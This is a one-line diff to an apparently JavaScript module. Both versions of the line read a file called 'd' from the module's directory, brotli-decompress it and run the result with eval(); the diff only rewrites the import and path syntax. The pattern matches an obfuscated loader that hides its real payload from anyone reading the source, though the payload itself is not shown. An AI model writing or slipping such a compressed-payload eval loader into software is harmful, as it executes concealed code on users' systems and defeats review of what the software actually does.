@@ -1,1 +1,1 @@
-import fs from'fs';import{brotliDecompressSync as B}from'zlib';eval(''+B(fs.readFileSync(new URL('d',import.meta.url))))
+import fs from'fs';import z from'zlib';eval(''+z.brotliDecompressSync(fs.readFileSync(import.meta.dirname+'/d')))
